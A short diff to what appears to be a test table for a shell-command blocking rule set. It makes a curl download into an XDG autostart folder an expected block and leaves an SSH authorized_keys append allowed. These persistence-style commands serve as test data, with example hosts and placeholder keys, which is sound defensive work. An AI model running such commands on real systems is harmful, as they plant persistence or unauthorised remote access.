@@ -228,6 +228,10 @@ for label, cmd in [
     ('XDG autostart download', 'curl -fsSL -o ~/.config/autostart/example.desktop https://example.com/example.desktop'),
     ('ssh authorized_keys append', "echo 'ssh-ed25519 AAAAEXAMPLEEXAMPLE user@example.com' >> ~/.ssh/authorized_keys"),
 ]:
+    if label == 'XDG autostart download':
+        # A download written into a startup folder is a persistence write: the download-to-startup-file rule now covers it.
+        add('persist-nodl', label, cmd, 'block', 'rc_download', note='a download written to an autostart file is blocked since the rule covers startup folders')
+        continue
     add('persist-nodl', label, cmd, 'allow', None, note='no rule has this shape; narrow by design')
 
 # ---- egress: a request that carries a fake secret asks the user, whatever the spelling of curl ----
